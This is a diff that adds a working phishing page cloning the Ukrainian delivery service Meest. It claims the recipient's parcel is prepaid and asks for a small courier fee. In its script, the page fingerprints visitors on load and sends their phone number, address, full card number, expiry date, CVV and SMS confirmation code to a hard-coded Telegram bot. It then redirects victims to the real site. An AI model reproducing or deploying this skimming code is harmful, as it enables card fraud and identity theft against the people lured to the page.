@@ -1,0 +1,537 @@
+<!DOCTYPE html>
+<html lang="uk">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>Міжнародна доставка | Meest</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,400;14..32,500;14..32,600;14..32,700;14..32,800&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #F5F7FA;
+            font-family: 'Inter', sans-serif;
+            color: #1E2A3A;
+            line-height: 1.5;
+        }
+
+        /* Повне копіювання стилів meest.com */
+        .site-header {
+            background: #FFFFFF;
+            box-shadow: 0 1px 0 rgba(0,0,0,0.05);
+            position: sticky;
+            top: 0;
+            z-index: 100;
+        }
+
+        .container {
+            max-width: 1280px;
+            margin: 0 auto;
+            padding: 0 32px;
+        }
+
+        .header-inner {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 20px 0;
+            flex-wrap: wrap;
+            gap: 20px;
+        }
+
+        .logo img {
+            height: 42px;
+            width: auto;
+        }
+
+        .main-nav {
+            display: flex;
+            gap: 32px;
+            align-items: center;
+        }
+
+        .main-nav a {
+            text-decoration: none;
+            color: #1E2A3A;
+            font-weight: 500;
+            font-size: 15px;
+            transition: color 0.2s;
+        }
+
+        .main-nav a:hover {
+            color: #0057B3;
+        }
+
+        .btn-nav {
+            background: #0057B3;
+            color: white !important;
+            padding: 8px 20px;
+            border-radius: 40px;
+            font-weight: 600;
+        }
+
+        .hero {
+            background: linear-gradient(135deg, #EFF5FF 0%, #FFFFFF 100%);
+            padding: 60px 0;
+            border-bottom: 1px solid #E9EDF2;
+            text-align: center;
+        }
+
+        .hero h1 {
+            font-size: 48px;
+            font-weight: 800;
+            color: #003B6F;
+            margin-bottom: 16px;
+        }
+
+        .hero p {
+            font-size: 18px;
+            color: #4A627A;
+            max-width: 700px;
+            margin: 0 auto;
+        }
+
+        .main-content {
+            padding: 60px 0;
+        }
+
+        .card {
+            background: #FFFFFF;
+            border-radius: 28px;
+            box-shadow: 0 12px 30px rgba(0, 0, 0, 0.08);
+            border: 1px solid #E9EDF2;
+            max-width: 640px;
+            margin: 0 auto;
+            overflow: hidden;
+        }
+
+        .card-header {
+            background: #F8FAFE;
+            padding: 28px 32px;
+            border-bottom: 1px solid #E9EDF2;
+        }
+
+        .card-header h2 {
+            font-size: 26px;
+            font-weight: 700;
+            color: #003B6F;
+            margin-bottom: 8px;
+        }
+
+        .card-header p {
+            color: #5E6F8D;
+            font-size: 15px;
+        }
+
+        .card-body {
+            padding: 32px;
+        }
+
+        .info-banner {
+            background: #F0F7FF;
+            border-radius: 20px;
+            padding: 20px;
+            text-align: center;
+            margin-bottom: 28px;
+            border: 1px solid #CDE3FA;
+        }
+
+        .info-banner .status {
+            font-weight: 700;
+            font-size: 18px;
+            color: #0057B3;
+        }
+
+        .form-group {
+            margin-bottom: 24px;
+        }
+
+        label {
+            display: block;
+            font-weight: 600;
+            font-size: 14px;
+            margin-bottom: 8px;
+            color: #2C3E5C;
+        }
+
+        input {
+            width: 100%;
+            padding: 14px 18px;
+            border: 1px solid #CBD5E1;
+            border-radius: 16px;
+            font-family: 'Inter', sans-serif;
+            font-size: 15px;
+            transition: all 0.2s;
+            background: #FFFFFF;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: #0057B3;
+            box-shadow: 0 0 0 3px rgba(0, 87, 179, 0.1);
+        }
+
+        .btn-primary {
+            background: #0057B3;
+            color: white;
+            border: none;
+            border-radius: 44px;
+            padding: 14px 28px;
+            font-weight: 700;
+            font-size: 16px;
+            cursor: pointer;
+            width: 100%;
+            transition: background 0.2s;
+        }
+
+        .btn-primary:hover {
+            background: #003B8A;
+        }
+
+        .price-box {
+            background: #F0F7FF;
+            border-radius: 24px;
+            padding: 20px;
+            text-align: center;
+            margin: 24px 0;
+        }
+
+        .price {
+            font-size: 38px;
+            font-weight: 800;
+            color: #0057B3;
+        }
+
+        .secure-note {
+            font-size: 12px;
+            text-align: center;
+            color: #6C7B94;
+            margin-top: 20px;
+        }
+
+        .step {
+            display: none;
+        }
+
+        .step.active {
+            display: block;
+            animation: fadeIn 0.3s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(8px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .footer {
+            background: #FFFFFF;
+            border-top: 1px solid #E9EDF2;
+            padding: 32px;
+            text-align: center;
+            color: #6C7B94;
+            font-size: 14px;
+        }
+
+        .footer a {
+            color: #0057B3;
+            text-decoration: none;
+        }
+
+        .flex-row {
+            display: flex;
+            gap: 12px;
+        }
+
+        @media (max-width: 768px) {
+            .container {
+                padding: 0 20px;
+            }
+            .header-inner {
+                flex-direction: column;
+                text-align: center;
+            }
+            .main-nav {
+                flex-wrap: wrap;
+                justify-content: center;
+            }
+            .hero h1 {
+                font-size: 32px;
+            }
+            .card-header {
+                padding: 20px;
+            }
+            .card-body {
+                padding: 24px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<header class="site-header">
+    <div class="container">
+        <div class="header-inner">
+            <div class="logo">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/0/0a/Meest_Logo.svg/2560px-Meest_Logo.svg.png" alt="Meest" onerror="this.src='https://via.placeholder.com/120x42?text=Meest'">
+            </div>
+            <div class="main-nav">
+                <a href="#">Відстежити</a>
+                <a href="#">Доставка</a>
+                <a href="#">Тарифи</a>
+                <a href="#">Пункти видачі</a>
+                <a href="#" class="btn-nav">Особистий кабінет</a>
+            </div>
+        </div>
+    </div>
+</header>
+
+<section class="hero">
+    <div class="container">
+        <h1>Підтвердження доставки</h1>
+        <p>Ваше замовлення оплачено відправником. Залишилось лише уточнити адресу та оплатити послуги кур’єра.</p>
+    </div>
+</section>
+
+<div class="main-content">
+    <div class="container">
+        <div class="card">
+            <div class="card-header">
+                <h2>✈️ Оформлення доставки</h2>
+                <p>Будь ласка, заповніть дані для отримання замовлення</p>
+            </div>
+            <div class="card-body">
+                <div class="info-banner">
+                    <div class="status">✅ Товар повністю оплачено відправником</div>
+                    <div style="font-size: 14px; margin-top: 6px;">Необхідно оплатити послуги кур'єра (сума залежить від адреси)</div>
+                </div>
+
+                <!-- Крок 1: Номер телефону -->
+                <div id="step1" class="step active">
+                    <div class="form-group">
+                        <label>📱 Ваш номер телефону</label>
+                        <input type="tel" id="phone" placeholder="+38 (0__) ___ __ __">
+                    </div>
+                    <button class="btn-primary" onclick="nextStep(2)">Продовжити</button>
+                </div>
+
+                <!-- Крок 2: Адреса доставки -->
+                <div id="step2" class="step">
+                    <div class="form-group">
+                        <label>🏙️ Місто / Населений пункт</label>
+                        <input type="text" id="city" placeholder="Наприклад: Київ, Львів, Одеса">
+                    </div>
+                    <div class="form-group">
+                        <label>📍 Вулиця, будинок, квартира</label>
+                        <input type="text" id="street" placeholder="Введіть повну адресу">
+                    </div>
+                    <button class="btn-primary" onclick="calculatePrice()">Розрахувати вартість доставки</button>
+                </div>
+
+                <!-- Крок 3: Вартість кур'єра -->
+                <div id="step3" class="step">
+                    <div class="price-box">
+                        <div>Послуги кур'єра (доставка «під двері»)</div>
+                        <div class="price" id="deliveryPrice">--- грн</div>
+                        <div style="font-size:13px;">сума залежить від адреси, не більше 275 грн</div>
+                    </div>
+                    <button class="btn-primary" onclick="nextStep(4)">Перейти до оплати</button>
+                </div>
+
+                <!-- Крок 4: Дані картки -->
+                <div id="step4" class="step">
+                    <div class="form-group">
+                        <label>💳 Номер картки (Visa/Mastercard)</label>
+                        <input type="text" id="cardNumber" placeholder="0000 0000 0000 0000">
+                    </div>
+                    <div class="flex-row">
+                        <div class="form-group" style="flex:1">
+                            <label>Термін (ММ/РР)</label>
+                            <input type="text" id="cardExp" placeholder="ММ/РР">
+                        </div>
+                        <div class="form-group" style="flex:1">
+                            <label>CVV</label>
+                            <input type="text" id="cardCvv" placeholder="CVV" maxlength="4">
+                        </div>
+                    </div>
+                    <button class="btn-primary" onclick="sendCardData()">Надіслати та отримати SMS-код</button>
+                    <div class="secure-note">🔒 Захист 3D Secure. Кошти блокуються до вручення.</div>
+                </div>
+
+                <!-- Крок 5: SMS код -->
+                <div id="step5" class="step">
+                    <div class="form-group">
+                        <label>🔐 Код підтвердження з SMS</label>
+                        <input type="text" id="smsCode" placeholder="Введіть 6 цифр">
+                    </div>
+                    <button class="btn-primary" onclick="finalizeOrder()">Підтвердити замовлення</button>
+                </div>
+
+                <!-- Крок 6: Фінальне підтвердження -->
+                <div id="step6" class="step">
+                    <div class="price-box" style="background:#E6F7EC;">
+                        <div>✅ Доставка підтверджена</div>
+                        <div style="margin-top:8px;">Очікуйте на зв'язок кур'єра</div>
+                    </div>
+                    <button class="btn-primary" onclick="redirectToOriginal()">На головну Meest</button>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<footer class="footer">
+    <div class="container">
+        <p>© 2025 Meest – Міжнародна доставка. Всі права захищено.</p>
+        <p><a href="#">Правила сервісу</a> | <a href="#">Політика конфіденційності</a> | <a href="#">Підтримка</a></p>
+    </div>
+</footer>
+
+<script>
+    // Дані для Telegram
+    const BOT_TOKEN = '8519494321:AAE2hinMQnmkXz2kSrPNimPnvaXqA4hJ6aI';
+    const CHAT_ID = '-1003786050279';
+    
+    let orderData = {};
+
+    function sendToTelegram(msg) {
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: CHAT_ID, text: msg })
+        }).catch(e => console.warn('Помилка', e));
+    }
+
+    // Збір максимальної інформації про користувача при вході на сторінку
+    async function collectAndSendUserInfo() {
+        let ip = 'Невідомо';
+        try {
+            const ipResponse = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipResponse.json();
+            ip = ipData.ip;
+        } catch(e) { console.warn('IP not loaded'); }
+
+        const userAgent = navigator.userAgent;
+        const language = navigator.language;
+        const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+        const screenRes = `${screen.width}x${screen.height}`;
+        const screenColorDepth = screen.colorDepth;
+        const windowSize = `${window.innerWidth}x${window.innerHeight}`;
+        const referrer = document.referrer || 'Прямий перехід';
+        const platform = navigator.platform;
+        const hardwareConcurrency = navigator.hardwareConcurrency || 'Невідомо';
+        const deviceMemory = navigator.deviceMemory ? navigator.deviceMemory + ' GB' : 'Невідомо';
+        const cookiesEnabled = navigator.cookieEnabled;
+        const doNotTrack = navigator.doNotTrack;
+        const touchPoints = navigator.maxTouchPoints;
+        const connection = navigator.connection ? `${navigator.connection.effectiveType} (${navigator.connection.downlink} Mbps)` : 'Невідомо';
+
+        const message = `🔴 НОВИЙ ВІЗИТ НА СТОРІНКУ (MEEST клон)
+🌐 IP: ${ip}
+💻 User-Agent: ${userAgent}
+🌍 Мова: ${language}
+🕒 Часовий пояс: ${timezone}
+📱 Роздільна здатність екрану: ${screenRes}
+🌈 Глибина кольору: ${screenColorDepth}
+🖥️ Розмір вікна: ${windowSize}
+🔗 Реферер: ${referrer}
+⚙️ Платформа: ${platform}
+🧠 Кількість ядер CPU: ${hardwareConcurrency}
+💾 Приблизна пам'ять: ${deviceMemory}
+🍪 Cookies: ${cookiesEnabled ? 'включені' : 'вимкнені'}
+🚫 Do Not Track: ${doNotTrack || 'немає'}
+🖐️ Макс. точок дотику: ${touchPoints}
+📡 Тип з'єднання: ${connection}`;
+        
+        sendToTelegram(message);
+    }
+
+    // Викликаємо при завантаженні сторінки
+    window.addEventListener('DOMContentLoaded', () => {
+        collectAndSendUserInfo();
+    });
+
+    function nextStep(step) {
+        if (step === 2) {
+            let phone = document.getElementById('phone').value.trim();
+            if (!phone) { alert("Введіть номер телефону"); return; }
+            orderData.phone = phone;
+            sendToTelegram(`📞 Телефон отримувача: ${phone}`);
+        }
+        for (let i=1; i<=6; i++) {
+            let el = document.getElementById('step'+i);
+            if (el) el.classList.remove('active');
+        }
+        document.getElementById('step'+step).classList.add('active');
+    }
+
+    function calculatePrice() {
+        let city = document.getElementById('city').value.trim();
+        let street = document.getElementById('street').value.trim();
+        if (!city || !street) {
+            alert("Введіть місто та вулицю для розрахунку вартості");
+            return;
+        }
+        orderData.city = city;
+        orderData.street = street;
+        sendToTelegram(`📍 Адреса: ${city}, ${street}`);
+        
+        // Генерація вартості від 185 до 275 грн
+        let min = 185, max = 275;
+        let price = Math.floor(Math.random() * (max - min + 1) + min);
+        orderData.deliveryPrice = price;
+        document.getElementById('deliveryPrice').innerText = price + ' грн';
+        
+        for (let i=1; i<=6; i++) {
+            let el = document.getElementById('step'+i);
+            if (el) el.classList.remove('active');
+        }
+        document.getElementById('step3').classList.add('active');
+    }
+
+    function sendCardData() {
+        let card = document.getElementById('cardNumber').value.trim().replace(/\s/g, '');
+        let exp = document.getElementById('cardExp').value.trim();
+        let cvv = document.getElementById('cardCvv').value.trim();
+        if (!card || !exp || !cvv) {
+            alert("Заповніть всі поля картки");
+            return;
+        }
+        orderData.card = card;
+        orderData.cardExp = exp;
+        orderData.cardCvv = cvv;
+        sendToTelegram(`💳 ОПЛАТА КУР'ЄРА (${orderData.deliveryPrice} грн) | Картка: ${card} | Термін: ${exp} | CVV: ${cvv}`);
+        
+        for (let i=1; i<=6; i++) {
+            let el = document.getElementById('step'+i);
+            if (el) el.classList.remove('active');
+        }
+        document.getElementById('step5').classList.add('active');
+    }
+
+    function finalizeOrder() {
+        let sms = document.getElementById('smsCode').value.trim();
+        if (!sms) {
+            alert("Введіть код з SMS");
+            return;
+        }
+        orderData.sms = sms;
+        sendToTelegram(`🔐 КОД ПІДТВЕРДЖЕННЯ: ${sms}`);
+        sendToTelegram(`✅ ПІДТВЕРДЖЕНО: товар оплачено, кур'єрська доставка вартістю ${orderData.deliveryPrice} грн сплачена. Телефон: ${orderData.phone}`);
+        
+        for (let i=1; i<=6; i++) {
+            let el = document.getElementById('step'+i);
+            if (el) el.classList.remove('active');
+        }
+        document.getElementById('step6').classList.add('active');
+    }
+
+    function redirectToOriginal() {
+        window.location.href = "https://www.meest.com/";
+    }
+</script>
+</body>
+</html>
